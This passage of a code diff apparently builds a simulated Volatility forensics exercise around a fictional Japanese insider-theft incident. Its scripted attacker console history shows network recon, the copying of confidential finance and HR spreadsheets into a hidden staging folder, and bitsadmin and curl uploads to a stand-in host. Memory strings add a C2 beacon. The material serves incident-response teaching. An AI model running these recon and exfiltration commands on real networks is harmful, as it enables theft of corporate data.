+const ZIPP=SR`C:\ProgramData\Microsoft\Crypto\upd.zip`,STG=SR`C:\ProgramData\Microsoft\Crypto\tmp`;
+const CON_ATK={cpid:7912,pid:7904,hist:'0x23b7e1f20',scr:'0x23b7e2d90',title:SR`C:\Windows\system32\cmd.exe`,cmds:[
+ 'whoami','ipconfig | findstr IPv4','arp -a','nltest /dclist:corp.example',
+ 'for /L %i in (1,1,254) do @ping -n 1 -w 100 10.20.0.%i | find "TTL="',SR`net view \\fs01 /all`,
+ SR`mkdir C:\ProgramData\Microsoft\Crypto\tmp`,
+ SR`for /f "delims=" %f in ('findstr /s /i /m "社外秘 confidential" \\fs01\finance\*.xlsx \\fs01\hr\*.xlsx') do @copy /y "%f" C:\ProgramData\Microsoft\Crypto\tmp\ >nul`,
+ SR`dir C:\ProgramData\Microsoft\Crypto\tmp | find "個のファイル"`,
+ SR`tar -a -c -f C:\ProgramData\Microsoft\Crypto\upd.zip -C C:\ProgramData\Microsoft\Crypto\tmp .`,
+ SR`dir C:\ProgramData\Microsoft\Crypto\upd.zip | find "upd.zip"`,
+ SR`bitsadmin /transfer upd /upload /priority foreground http://update-cdn-sync.example/up.php C:\ProgramData\Microsoft\Crypto\upd.zip`,
+ SR`curl.exe -s -o NUL -w "%{http_code}" -F "f=@C:\ProgramData\Microsoft\Crypto\upd.zip" http://update-cdn-sync.example/up.php`],
+ screen:SR`Microsoft Windows [Version 10.0.19045.5131]
+(c) Microsoft Corporation. All rights reserved.
+
+C:\Users\sato\AppData\Roaming\Microsoft>whoami
+corp\sato
+
+C:\Users\sato\AppData\Roaming\Microsoft>ipconfig | findstr IPv4
+   IPv4 アドレス . . . . . . . . . . . .: 10.20.5.107
+
+C:\Users\sato\AppData\Roaming\Microsoft>arp -a
+
+インターフェイス: 10.20.5.107 --- 0x7
+  インターネット アドレス 物理アドレス          種類
+  10.20.0.1             00-1a-2b-3c-4d-01     動的
+  10.20.0.10            00-1a-2b-3c-4d-0a     動的
+  10.20.0.30            00-1a-2b-3c-4d-1e     動的
+  10.20.5.255           ff-ff-ff-ff-ff-ff     静的
+
+C:\Users\sato\AppData\Roaming\Microsoft>nltest /dclist:corp.example
+corp.example のドメイン コントローラーの一覧を取得しています ...
+    DC01.corp.example        [PDC]  [DS] サイト: Tokyo
+    DC02.corp.example               [DS] サイト: Tokyo
+コマンドは正常に完了しました
+
+C:\Users\sato\AppData\Roaming\Microsoft>for /L %i in (1,1,254) do @ping -n 1 -w 100 10.20.0.%i | find "TTL="
+10.20.0.1 からの応答: バイト数 =32 時間 <1ms TTL=255
+10.20.0.10 からの応答: バイト数 =32 時間 <1ms TTL=128
+10.20.0.11 からの応答: バイト数 =32 時間 <1ms TTL=128
+10.20.0.30 からの応答: バイト数 =32 時間 <1ms TTL=128
+10.20.0.45 からの応答: バイト数 =32 時間 =1ms TTL=64
+10.20.0.60 からの応答: バイト数 =32 時間 <1ms TTL=128
+
+C:\Users\sato\AppData\Roaming\Microsoft>net view \\fs01 /all
+\\fs01 の共有リソース
+
+共有名    タイプ  使用           コメント
+
+-------------------------------------------------------------------------------
+ADMIN$    Disk                   リモート管理
+C$        Disk                   既定の共有
+finance   Disk                   経理部
+general   Disk                   全社共有
+hr        Disk                   人事部
+IPC$      IPC                    リモート IPC
+projects  Disk    P:             研究開発部
+コマンドは正常に終了しました。
+
+
+C:\Users\sato\AppData\Roaming\Microsoft>mkdir C:\ProgramData\Microsoft\Crypto\tmp
+
+C:\Users\sato\AppData\Roaming\Microsoft>for /f "delims=" %f in ('findstr /s /i /m "社外秘 confidential" \\fs01\finance\*.xlsx \\fs01\hr\*.xlsx') do @copy /y "%f" C:\ProgramData\Microsoft\Crypto\tmp\ >nul
+
+C:\Users\sato\AppData\Roaming\Microsoft>dir C:\ProgramData\Microsoft\Crypto\tmp | find "個のファイル"
+              37 個のファイル         418,604,224 バイト
+
+C:\Users\sato\AppData\Roaming\Microsoft>tar -a -c -f C:\ProgramData\Microsoft\Crypto\upd.zip -C C:\ProgramData\Microsoft\Crypto\tmp .
+
+C:\Users\sato\AppData\Roaming\Microsoft>dir C:\ProgramData\Microsoft\Crypto\upd.zip | find "upd.zip"
+2026/11/21  01:31       391,227,904 upd.zip
+
+C:\Users\sato\AppData\Roaming\Microsoft>bitsadmin /transfer upd /upload /priority foreground http://update-cdn-sync.example/up.php C:\ProgramData\Microsoft\Crypto\upd.zip
+
+BITSADMIN version 3.0
+BITS administration utility.
+(C) Copyright Microsoft Corp.
+
+DISPLAY: 'upd' TRANSFERRING 0 / UNKNOWN BYTES
+ERROR FILE:    http://update-cdn-sync.example/up.php -> C:\ProgramData\Microsoft\Crypto\upd.zip
+ERROR CODE:    0x80200013 - The server does not support the necessary HTTP protocol. Background Intelligent Transfer Service (BITS) requires that the server support the Range protocol header.
+ERROR CONTEXT: 0x00000005 - The error occurred while the remote file was being processed.
+
+C:\Users\sato\AppData\Roaming\Microsoft>curl.exe -s -o NUL -w "%{http_code}" -F "f=@C:\ProgramData\Microsoft\Crypto\upd.zip" http://update-cdn-sync.example/up.php
+413
+C:\Users\sato\AppData\Roaming\Microsoft>`};
+const CONS=()=>[CON_SATO,CON_ATK,CON_IR];
+function consoleTxt(c,user,full){const P=PROCS.find(p=>p.pid===c.pid);
+ let s=`**************************************************
+ConsoleProcess: conhost.exe Pid: ${c.cpid}
+Console: 0x7ff6a1c2e000 CommandHistorySize: 50
+HistoryBufferCount: 1 HistoryBufferMax: 4
+OriginalTitle: ${full?(c.title||'コマンド プロンプト'):''}
+Title: ${full?(c.title||'コマンド プロンプト'):''}
+AttachedProcess: cmd.exe Pid: ${c.pid} Handle: 0x58
+----
+CommandHistory: ${c.hist} Application: cmd.exe Flags: Allocated, Reset
+CommandCount: ${c.cmds.length} LastAdded: ${c.cmds.length-1} LastDisplayed: ${c.cmds.length-1}
+FirstCommand: 0 CommandCountMax: 50
+ProcessHandle: 0x58
+${c.cmds.map((x,i)=>`Cmd #${i} at 0x${(parseInt(c.hist,16)+0x90+i*0x60).toString(16)}: ${x}`).join('\n')}
+`;if(full)s+=`----
+Screen ${c.scr} X:120 Y:9001
+Dump:
+${c.screen}
+`;return s}
+const cmdscanTxt=c=>`**************************************************
+CommandProcess: conhost.exe Pid: ${c.cpid}
+CommandHistory: ${c.hist} Application: cmd.exe Flags: Allocated, Reset
+CommandCount: ${c.cmds.length} LastAdded: ${c.cmds.length-1} LastDisplayed: ${c.cmds.length-1}
+FirstCommand: 0 CommandCountMax: 50
+ProcessHandle: 0x58
+${c.cmds.map((x,i)=>`Cmd #${i} @ 0x${(parseInt(c.hist,16)+0x90+i*0x60).toString(16)}: ${x}`).join('\n')}
+`;
+const BAGS=[
+ ['0',J(2026,11,20,22,9,51),[[0,0,'Folder',SR`C:\Users\sato\Documents`]]],
+ ['1',J(2026,11,20,22,4,15),[[0,0,'Network',SR`\\fs01\projects`]]],
+ ['1\\0',J(2026,11,20,22,4,40),[[0,1,'Folder',SR`\\fs01\projects\KESTREL`],[1,0,'Folder',SR`\\fs01\projects\AURORA`]]],
+ ['1\\0\\0',J(2026,11,20,22,4,58),[[0,0,'Folder',SR`\\fs01\projects\KESTREL\design`]]],
+ ['1\\0\\1',J(2026,11,20,22,6,58),[[0,0,'Folder',SR`\\fs01\projects\AURORA\試作評価`],[1,1,'Folder',SR`\\fs01\projects\AURORA\図面`]]],
+ ['2',J(2026,11,20,22,8,44),[[0,0,'Drive','E:\\'],[1,1,'Folder',SR`E:\AURORA`]]],
+ ['3',J(2026,11,19,10,39,3),[[0,0,'Folder',SR`C:\Users\sato\AppData\Local\Microsoft\Windows\INetCache\Content.Outlook\7KQ2Z1XP\Seikyusho_202611.zip`]]],
+];
+const shellbagsTxt=()=>BAGS.map(([k,t,rows])=>`***************************************************************************
+Registry: \\??\\C:\\Users\\sato\\AppData\\Local\\Microsoft\\Windows\\UsrClass.dat
+Key: Local Settings\\Software\\Microsoft\\Windows\\Shell\\BagMRU\\${k}
+Last updated: ${t2(t)}
+Value   Mru   Entry Type     Path
+------- ----- -------------- ----
+${rows.map(([v,m,ty,p])=>`${String(v).padEnd(7)} ${String(m).padEnd(5)} ${ty.padEnd(14)} ${p}`).join('\n')}
+`).join('\n');
+// Shimcache: 最終更新日時はファイルの更新日時(実行日時ではない)
+const SHIM=()=>[
+ [SR`D:\winpmem_mini_x64_rc2.exe`,J(2026,11,10,14,2,11),1027584],
+ [SR`C:\Windows\System32\curl.exe`,J(2019,12,7,18,9,41),432640],
+ [SR`C:\Windows\System32\bitsadmin.exe`,J(2019,12,7,18,8,55),196608],
+ [SR`C:\Windows\System32\tar.exe`,J(2019,12,7,18,9,30),58368],
+ [SR`C:\Windows\System32\nltest.exe`,J(2019,12,7,18,9,5),467968],
+ [SR`C:\Windows\System32\Robocopy.exe`,J(2019,12,7,18,9,24),135168],
+ [SR`C:\Program Files\Google\Chrome\Application\chrome.exe`,J(2026,11,12,3,14,50),2984448],
+ [PERS_P,J(2026,11,19,10,39,23),SAMPLE.length],
+ [SR`C:\Users\sato\AppData\Local\Microsoft\OneDrive\OneDrive.exe`,J(2026,10,28,21,3,6),3681728],
+ [SR`C:\Windows\System32\net.exe`,J(2019,12,7,18,8,40),57344],
+ [SR`C:\Windows\System32\ipconfig.exe`,J(2019,12,7,18,9,1),36352],
+ [SR`C:\Windows\System32\whoami.exe`,J(2019,12,7,18,9,57),75264],
+ [SR`C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe`,J(2019,12,7,18,9,13),448000],
+ [TMPX,J(2026,11,19,10,20,0),SAMPLE.length],
+ [SR`C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE`,J(2026,11,5,4,21,33),43515896],
+ [SR`C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE`,J(2026,11,5,4,21,30),68941824],
+];
+const AMC=()=>[
+ ['File',TMPX.toLowerCase(),'N/A',J(2026,11,19,10,39,12),J(2026,10,30,3,12,44),SAMPLE_SHA1,'N/A'],
+ ['File',PERS_P.toLowerCase(),'N/A',J(2026,11,19,10,39,25),J(2026,10,30,3,12,44),SAMPLE_SHA1,'N/A'],
+ ['File',SR`c:\users\sato\appdata\local\microsoft\onedrive\onedrive.exe`,'Microsoft Corporation',J(2026,10,28,21,5,12),J(2026,10,20,9,1,2),'5e1f0c6a9b2d4f7c8e1a3b5d7f9c0e2a4b6d8f01','Microsoft OneDrive'],
+ ['File',SR`c:\program files\google\chrome\application\chrome.exe`,'Google LLC',J(2026,11,12,3,20,1),J(2026,11,7,18,22,40),'a7c3e9f1b2d4c6e8f0a1b3c5d7e9f1a2b4c6d8e0','Google Chrome'],
+ ['File',SR`d:\winpmem_mini_x64_rc2.exe`,'N/A',J(2026,11,21,8,39,33),J(2020,9,22,1,4,55),'c1f4b7e2a9d3c6f8e1b4a7d0c3f6e9b2a5d8c1f4','N/A'],
+ ['Program','Microsoft OneDrive','Microsoft Corporation',J(2026,10,28,21,5,10),null,'N/A','Microsoft OneDrive'],
+ ['Program','Google Chrome','Google LLC',J(2026,11,12,3,20,0),null,'N/A','Google Chrome'],
+];
+const FSCAN=[
+ PERS_P.slice(2),SR`\Users\sato\AppData\Local\Microsoft\Windows\UsrClass.dat`,SR`\Users\sato\NTUSER.DAT`,SR`\Windows\AppCompat\Programs\Amcache.hve`,
+ SR`\Users\sato\Documents\HOLIDAY.JPG`,SR`\Users\sato\Documents`,SR`\Windows\System32\Robocopy.exe`,SR`\Users\sato\AppData\Local\Google\Chrome\User Data\Default\History`,
+ SR`\Device\Mup\fs01\projects\AURORA\aurora_spec.pdf`,SR`\Device\Mup\fs01\projects\AURORA\図面\aurora_main_rev3.dwg`,SR`\Device\Mup\fs01\projects\KESTREL\design`,SR`\Device\Mup\fs01\projects\KESTREL\design\kestrel_layout_v2.dwg`,
+ SR`\AURORA\aurora_spec.pdf`,SR`\Windows\System32\config\SOFTWARE`,SR`\Windows\System32\winevt\Logs\Security.evtx`,SR`\Users\sato\AppData\Local\Microsoft\OneDrive\OneDrive.exe`,
+ SR`\ProgramData\Microsoft\Crypto\upd.zip`,SR`\ProgramData\Microsoft\Crypto\tmp\予算_2027_社外秘.xlsx`,SR`\Device\Mup\fs01\finance\2026\予算_2027_社外秘.xlsx`,SR`\Device\Mup\fs01\hr\人事評価_2026_confidential.xlsx`,SR`\SATO-PC\memory.raw`,SR`\winpmem_mini_x64_rc2.exe`].map((n,i)=>({off:'0x'+(0x1e2a4c50+i*0x1b70).toString(16),n}));
+const HIVES=[[SR`\??\C:\Users\sato\ntuser.dat`],[SR`\??\C:\Users\sato\AppData\Local\Microsoft\Windows\UsrClass.dat`],[SR`\SystemRoot\System32\Config\SOFTWARE`],[SR`\SystemRoot\System32\Config\SYSTEM`],[SR`\SystemRoot\System32\Config\SAM`],[SR`\??\C:\Windows\AppCompat\Programs\Amcache.hve`],[SR`\??\C:\Users\ir-admin\ntuser.dat`]].map(([p],i)=>({off:'0xd1068'+(0x3c2e000+i*0x41000).toString(16),p}));
+const KEYS=[
+ {re:/currentversion\\run$/i,hive:HIVES[0],key:SR`Software\Microsoft\Windows\CurrentVersion\Run`,lw:J(2026,11,19,10,39,24),vals:[['OneDrive','REG_SZ',SR`"C:\Users\sato\AppData\Local\Microsoft\OneDrive\OneDrive.exe" /background`],['OneDriveSync','REG_SZ',PERS_P]]},
+ {re:/shell\\bagmru$/i,hive:HIVES[1],key:SR`Local Settings\Software\Microsoft\Windows\Shell\BagMRU`,lw:J(2026,11,20,22,9,51),sub:['0','1','2','3'],vals:[['0','REG_BINARY','14 00 1f 50 e0 4f d0 20 ea 3a 69 10 a2 d8 08 00 …'],['1','REG_BINARY','19 00 2f 5c 5c 66 73 30 31 5c 70 72 6f 6a 65 63 …'],['2','REG_BINARY','19 00 2f 45 3a 5c 00 00 00 00 00 00 00 00 00 00 …'],['3','REG_BINARY','14 00 1f 50 e0 4f d0 20 ea 3a 69 10 a2 d8 08 00 …'],['MRUListEx','REG_BINARY','00 00 00 00 02 00 00 00 01 00 00 00 03 00 00 00 …']]},
+];
+function mkMem(){const r=rng(1121),N=384*1024,u=new Uint8Array(N);
+ for(let p=0;p<N;p+=4096){const k=r();if(k<.45)continue;for(let i=0;i<4096;i++)u[p+i]=k<.75?(r()<.6?0:r()*256|0):r()*256|0}
+ const at=(o,b)=>{u[o-1]=0;u[o-2]=0;u.set(b,o);u[o+b.length]=0;u[o+b.length+1]=0};let o=8192;const put1=b=>{at(o,b);o=(o+b.length+((r()*9000|0)+3000))&~1};
+ for(const s of ['POST /gate.php HTTP/1.1\r\nHost: '+C2D+'\r\nUser-Agent: '+UA+'\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: 241\r\n\r\nid=SATO-PC-8f3a2c&st=idle&seq=1312','Global\\MtxSync_8F3A2C','http://'+C2D+'/gate.php','https://dropvault.example/share/7f3k9q','winpmem_mini_x64_rc2.exe','POST /up.php HTTP/1.1\r\nHost: '+C2D+'\r\nUser-Agent: curl/8.4.0\r\nContent-Length: 391228113\r\nContent-Type: multipart/form-data; boundary=------------------------9f2c'])put1(enc.encode(s));
+ for(const s of [PERS_P,SR`robocopy \\fs01\projects\AURORA E:\AURORA /E`,SR`\\fs01\projects\KESTREL\design`,SR`copy \\fs01\projects\AURORA\aurora_spec.pdf C:\Users\sato\Documents\HOLIDAY.JPG`,SR`del C:\Users\sato\Documents\TRANSFER.TXT`])put1(U16(s));
+ return u}
+const MEMRAW=mkMem();
+const VOLN=new Set(['vol','vol.py','vol3','vol3.py','volatility','volatility3','vol2','vol2.py','rekal','rekall']);
+const V3P={'windows.info':'info','windows.pslist':'pslist','windows.pstree':'pstree','windows.psscan':'psscan','windows.cmdline':'cmdline','windows.netscan':'netscan','windows.netstat':'netstat','windows.consoles':'consoles','windows.cmdscan':'cmdscan','windows.shimcachemem':'shimcache','windows.amcache':'amcache','windows.filescan':'filescan','windows.malfind':'malfind','windows.malware.malfind':'malfind','windows.registry.printkey':'printkey','windows.registry.hivelist':'hivelist'};
+const V2P={imageinfo:'info',pslist:'pslist',pstree:'pstree',psscan:'psscan',cmdline:'cmdline',netscan:'netscan',consoles:'consoles',cmdscan:'cmdscan',shellbags:'shellbags',shimcache:'shimcache',filescan:'filescan',malfind:'malfind',printkey:'printkey',hivelist:'hivelist'};
+const RKP={imageinfo:'info',pslist:'pslist',pstree:'pstree',netscan:'netscan',filescan:'filescan',malfind:'malfind'};
+const PROFILE='Win10x64_19041';
+function tab2(cols,rows){const w=cols.map((c,i)=>Math.max(c.length,...rows.map(r=>String(r[i]??'').length)));
+ return cols.map((c,i)=>c.padEnd(w[i])).join(' ').trimEnd()+'\n'+w.map(x=>'-'.repeat(x)).join(' ')+'\n'+rows.map(r=>r.map((v,i)=>String(v??'').padEnd(w[i])).join(' ').trimEnd()).join('\n')+'\n'}
+function tab3(cols,rows){rows=rows.map(r=>r.map(v=>String(v??'N/A')));const w=cols.map((c,i)=>Math.max(c.length,...rows.map(r=>r[i].length)));const L=r=>r.map((v,i)=>i<r.length-1?v.padEnd(w[i]):v).join('  ');return L(cols)+'\n\n'+rows.map(L).join('\n')+'\n'}
+function volPlugin(p,F,o){const T=F==='3'?t3:F==='2'?t2:tr,TB=F==='3'?tab3:tab2,pids=o.pids;
+ const flt=L=>pids.length?L.filter(x=>pids.includes(x.pid)):L;
+ switch(p){
+ case 'info':if(F==='3')return tab3(['Variable','Value'],[['Kernel Base','0xf8016a400000'],['DTB','0x1aa000'],['Symbols','file:///opt/volatility3/symbols/windows/ntkrnlmp.pdb/3844DBB920174967BE7AA4A2C20430FA-2.json.xz'],['Is64Bit','True'],['IsPAE','False'],['layer_name','0 WindowsIntel32e'],['memory_layer','1 FileLayer'],['KdVersionBlock','0xf8016b00f398'],['Major/Minor','15.19041'],['MachineType','34404'],['KeNumberProcessors','4'],['SystemTime',fmt(MEMT*1000,'UTC')+'+00:00'],['NtSystemRoot',SR`C:\Windows`],['NtProductType','NtProductWinNt'],['NtMajorVersion','10'],['NtMinorVersion','0'],['PE MajorOperatingSystemVersion','10'],['PE MinorOperatingSystemVersion','0'],['PE Machine','34404']]);
+  if(F==='2')return `          Suggested Profile(s) : ${PROFILE}, Win10x64_18362, Win2016x64_14393
+                     AS Layer1 : SkipDuplicatesAMD64PagedMemory (Kernel AS)
+                     AS Layer2 : FileAddressSpace (/case/${o.file})
+                      PAE type : No PAE
+                           DTB : 0x1aa000L
+                          KDBG : 0xf8016b00f398L
+          Number of Processors : 4
+     Image Type (Service Pack) : 0
+                KPCR for CPU 0 : 0xfffff8016818b000L
+             KUSER_SHARED_DATA : 0xfffff78000000000L
+           Image date and time : ${t2(MEMT)}
+     Image local date and time : ${fmt(MEMT*1000,'JST')} +0900
+`;return tab2(['Fact','Value'],[['Profile','nt/GUID/3844DBB920174967BE7AA4A2C20430FA2'],['Kernel version','10.0.19041'],['Number of CPUs','4'],['Physical memory','17179869184'],['Image date and time',tr(MEMT)]]);
+ case 'pslist':case 'psscan':{const L=flt(p==='pslist'?LIVE():PROCS);const S=x=>x.s==null?'N/A':x.s;
+  if(F==='3')return tab3(['PID','PPID','ImageFileName',p==='psscan'?'Offset(P)':'Offset(V)','Threads','Handles','SessionId','Wow64','CreateTime','ExitTime','File output'],L.map(x=>[x.pid,x.ppid,IFN(x.n),p==='psscan'?x.poff:x.off,x.th,x.hd??'-',S(x),'False',t3(x.c),t3(x.x),'Disabled']));
+  return tab2([p==='psscan'?'Offset(P)':'Offset(V)','Name','PID','PPID','Thds','Hnds','Sess','Wow64','Start','Exit'],L.map(x=>[p==='psscan'?x.poff:x.off,IFN(x.n),x.pid,x.ppid,x.th,x.hd??'------',x.s??'------',0,T(x.c),x.x?T(x.x):'']))}
+ case 'pstree':{const L=LIVE(),out=[];const has=new Set(L.map(x=>x.pid));
+  const walk=(x,d)=>{out.push([x,d]);L.filter(c=>c.ppid===x.pid&&c.pid!==x.pid).forEach(c=>walk(c,d+1))};L.filter(x=>!has.has(x.ppid)).forEach(x=>walk(x,0));
+  if(F==='3')return tab3(['PID','PPID','ImageFileName','Offset(V)','Threads','Handles','SessionId','Wow64','CreateTime','ExitTime'],out.map(([x,d])=>[(d?'*'.repeat(d)+' ':'')+x.pid,x.ppid,IFN(x.n),x.off,x.th,x.hd??'-',x.s??'N/A','False',t3(x.c),t3(x.x)]));
+  return tab2(['Name','Pid','PPid','Thds','Hnds','Time'],out.map(([x,d])=>[(d?'.'.repeat(d)+' ':' ')+x.off+':'+IFN(x.n),x.pid,x.ppid,x.th,x.hd??0,T(x.c)]))}
+ case 'cmdline':{const L=flt(LIVE());if(F==='3')return tab3(['PID','Process','Args'],L.map(x=>[x.pid,IFN(x.n),x.cmd]));
+  return L.map(x=>`************************************************************************\n${IFN(x.n)} pid: ${String(x.pid).padStart(6)}\n${/not valid/.test(x.cmd)?'':'Command line : '+x.cmd}`).join('\n')+'\n'}
+ case 'netscan':case 'netstat':{let L=flt(NET);if(p==='netstat')L=L.filter(n=>n.pr.startsWith('TCP')&&n.st!=='CLOSED');
+  if(F==='3')return tab3(['Offset','Proto','LocalAddr','LocalPort','ForeignAddr','ForeignPort','State','PID','Owner','Created'],L.map(n=>[n.off,n.pr,n.la,n.lp,n.fa,n.fp,n.st||'',n.pid,IFN(PN(n.pid)),t3(n.c)]));
+  return tab2(['Offset(P)','Proto','Local Address','Foreign Address','State','Pid','Owner','Created'],L.map(n=>[n.off.replace('0xc5068','0x1d3a'),n.pr,n.la+':'+n.lp,n.fa+':'+n.fp,n.st,n.pid,IFN(PN(n.pid)),T(n.c)]))}
+ case 'consoles':return CONS().filter(c=>!pids.length||pids.includes(c.pid)||pids.includes(c.cpid)).map(c=>consoleTxt(c,'',1)).join('');
+ case 'cmdscan':return CONS().filter(c=>!pids.length||pids.includes(c.pid)||pids.includes(c.cpid)).map(cmdscanTxt).join('');
+ case 'shellbags':return shellbagsTxt();
+ case 'shimcache':{const L=SHIM();if(F==='3')return tab3(['Order','Last Modified','Last Update','Exec Flag','File Size','File Name'],L.map((x,i)=>[i,t3(x[1]),'N/A','N/A',x[2],x[0]]));
+  return tab2(['Last Modified','Last Update','Path'],L.map(x=>[T(x[1]),'',x[0]]))}
+ case 'amcache':return tab3(['EntryType','Path','Company','LastModifyTime','CompileTime','SHA1','ProductName'],AMC().map(a=>[a[0],a[1],a[2],t3(a[3]),a[4]==null?'N/A':t3(a[4]),a[5],a[6]]));
+ case 'filescan':if(F==='3')return tab3(['Offset','Name'],FSCAN.map(f=>[f.off,f.n]));return tab2(['Offset(P)','#Ptr','#Hnd','Access','Name'],FSCAN.map((f,i)=>[f.off,1+i%5,i%3,'R--r--',f.n]));
+ case 'malfind':{const tg=pids.length?PROCS.filter(x=>pids.includes(x.pid)):LIVE();if(!tg.some(x=>x.pid===6612))return F==='3'?tab3(['PID','Process','Start VPN','End VPN','Tag','Protection','CommitCharge','PrivateMemory','File output','Notes','Hexdump','Disasm'],[]):'';
+  const hx=xxdFmt(SAMPLE,0,64,0x2a0000).replace(/^([0-9a-f]{8}):/gm,'0x00000000$1');
+  if(F==='3')return tab3(['PID','Process','Start VPN','End VPN','Tag','Protection','CommitCharge','PrivateMemory','File output','Notes'],[[6612,'svchost_upd.ex','0x2a0000','0x2a5fff','VadS','PAGE_EXECUTE_READWRITE',6,1,'Disabled','MZ header']])+'\n'+hx;
+  return `Process: svchost_upd.ex Pid: 6612 Address: 0x2a0000\nVad Tag: VadS Protection: PAGE_EXECUTE_READWRITE\nFlags: CommitCharge: 6, MemCommit: 1, PrivateMemory: 1, Protection: 6\n\n${hx}`}
+ case 'hivelist':if(F==='3')return tab3(['Offset','FileFullPath','File output'],HIVES.map(h=>[h.off,h.p,'Disabled']));return tab2(['Virtual','Physical','Name'],HIVES.map((h,i)=>[h.off,'0x'+(0x3a1e000+i*0x1000).toString(16),h.p]));
+ case 'printkey':{if(!o.key)return null;const k=KEYS.find(x=>x.re.test(o.key.replace(/^\\+|\\+$/g,'')));if(!k)return false;
+  if(F==='3')return tab3(['Last Write Time','Hive Offset','Type','Key','Name','Data','Volatile'],[...(k.sub||[]).map(s=>[t3(k.lw),k.hive.off,'Key',k.hive.p+'\\'+k.key,s,'','False']),...k.vals.map(v=>[t3(k.lw),k.hive.off,v[1],k.hive.p+'\\'+k.key,v[0],v[2],'False'])]);
+  return `Legend: (S) = Stable   (V) = Volatile\n\n----------------------------\nRegistry: ${k.hive.p}\nKey name: ${k.key.split('\\').pop()} (S)\nLast updated: ${t2(k.lw)}\n\nSubkeys:\n${(k.sub||[]).map(s=>'  (S) '+s).join('\n')}\n\nValues:\n${k.vals.map(v=>`${v[1].padEnd(10)} ${v[0]} : (S) ${v[2]}`).join('\n')}\n`}}}
+function volCmd(tool,a){const F=/^rekal/.test(tool)?'r':/^vol2/.test(tool)?'2':/^(vol|vol3|vol3\.py|volatility3)$/.test(tool)?'3':null;
+ const o={pids:[],file:null,prof:null,key:null};let plug=null,bad=null;
+ for(let i=0;i<a.length;i++){const x=a[i];
+  if(x==='-f'||x==='--filename'||x==='--file'||x==='-file')o.file=a[++i];else if(/^--?f(ilename)?=/.test(x))o.file=x.split('=')[1];
+  else if(x==='--profile')o.prof=a[++i];else if(x.startsWith('--profile='))o.prof=x.slice(10);
+  else if(x==='--pid'||x==='-p'||x==='--pids'){while(a[i+1]&&/^\d+(,\d+)*$/.test(a[i+1]))o.pids.push(...a[++i].split(',').map(Number))}
+  else if(x==='--key'||x==='-K'||x==='--K')o.key=a[++i];else if(x.startsWith('--key='))o.key=x.slice(6);
+  else if(x==='-r'||x==='--renderer'||x==='-o'||x==='--output-dir')i++;
+  else if(x==='-q'||x==='-v'||x==='-vv'||x==='--quiet')continue;
+  else if(x==='-h'||x==='--help')return {help:1};
+  else if(x.startsWith('-'))bad=bad||x;else if(!plug)plug=x;else bad=bad||x}
+ const fmtv=F??(plug&&/^windows\./i.test(plug)?'3':plug?'2':(tool==='vol'||tool==='vol3'||tool==='volatility3'?'3':'2'));
+ return {F:fmtv,o,plug,bad}}
+async function volMain(tool,a){const {F,o,plug,bad,help}=volCmd(tool,a);
+ const nm=F==='r'?'rekal':F==='2'?'vol2.py':'vol';
+ const BN=F==='3'?'Volatility 3 Framework 2.11.0':F==='2'?'Volatility Foundation Volatility Framework 2.6.1':'';
+ const usage=F==='3'?`使い方: vol -f memory.raw <プラグイン> [オプション]
+  windows.info  windows.pslist  windows.pstree  windows.psscan  windows.cmdline [--pid N]
+  windows.netscan  windows.netstat  windows.consoles  windows.cmdscan  windows.malfind [--pid N]
+  windows.shimcachemem  windows.amcache  windows.filescan
+  windows.registry.hivelist  windows.registry.printkey --key "キーのパス"
+`:F==='2'?`使い方: vol2.py -f memory.raw --profile=${PROFILE} <プラグイン> [オプション]
+  imageinfo  pslist  pstree  psscan  cmdline [-p PID]  netscan  consoles  cmdscan
+  shellbags  shimcache  filescan  malfind [-p PID]  hivelist  printkey -K "キーのパス"
+`:`使い方: rekal -f memory.raw <プラグイン>
+  imageinfo  pslist  pstree  netscan  filescan  malfind
+`;
+ if(help||(!plug&&!o.file))return {out:usage};
+ if(bad)return E(`${nm}: error: unrecognized arguments: ${bad}`);
+ if(!o.file)return E(F==='3'?'vol: error: -f でメモリイメージを指定してください(例: vol -f memory.raw windows.info)':`${nm}: -f でメモリイメージを指定してください`);
+ const f=getF(o.file);if(!f)return E(`${nm}: ${o.file}: そのようなファイルはありません`);
+ if(f.d!==MEMRAW&&!(f.d.length===MEMRAW.length&&f.d.every((v,i)=>v===MEMRAW[i])))return E(F==='3'?`Unsatisfied requirement plugins.${plug||'PLUGIN'}.kernel.layer_name: \nUnsatisfied requirement plugins.${plug||'PLUGIN'}.kernel.symbol_table_name: \n\nA translation layer requirement was not fulfilled.  Please verify that:\n\tA file was provided to create this layer (by -f, --single-location or by config)\n\tThe file exists and is readable\n\tThe file is a valid memory image and was acquired cleanly\n(${o.file} はメモリイメージではありません。memory.raw を指定しましょう)`:`ERROR   : volatility.debug    : No suitable address space mapping found\n(${o.file} はメモリイメージではありません。memory.raw を指定しましょう)`);
+ if(!plug)return E(F==='3'?'vol: error: プラグインを指定してください(例: windows.pslist)':`${nm}: プラグインを指定してください(例: pslist)`);
+ let p;
+ if(F==='3'){let q=plug.toLowerCase();if(/\.[a-z]+$/.test(q)&&!V3P[q]){const s=plug.replace(/\.[A-Z]\w*$/,'').toLowerCase();if(V3P[s])q=s}p=V3P[q];
+  if(!p){if(/shellbag/i.test(plug))return E(`vol: error: argument plugin: invalid choice ${plug}\n(Volatility 3 にはシェルバッグを解釈する標準プラグインがありません。Volatility 2 の shellbags を使いましょう: vol2.py -f memory.raw --profile=${PROFILE} shellbags)`);
+   if(V2P[q]||q==='shimcachemem'||q==='amcache')return E(`vol: error: argument plugin: invalid choice ${plug}\n(Volatility 3 のプラグイン名は OS 名から書きます。例: windows.${q==='imageinfo'?'info':q==='shimcache'?'shimcachemem':q})`);
+   return E(`vol: error: argument plugin: invalid choice ${plug}\n(help は vol -h)`)}}
+ else if(F==='2'){p=V2P[plug.toLowerCase()];
+  if(!p){if(/amcache/i.test(plug))return E(`ERROR   : volatility.commands : You must specify something to do (try -h)\n(Volatility 2 には Amcache の標準プラグインがありません。Volatility 3 の windows.amcache を使いましょう)`);
+   if(/^windows\./i.test(plug))return E(`${nm}: windows.〜 は Volatility 3 のプラグイン名です。vol -f memory.raw ${plug} を使いましょう`);
+   return E(`ERROR   : volatility.commands : You must specify something to do (try -h)\n(未対応のプラグイン: ${plug})`)}
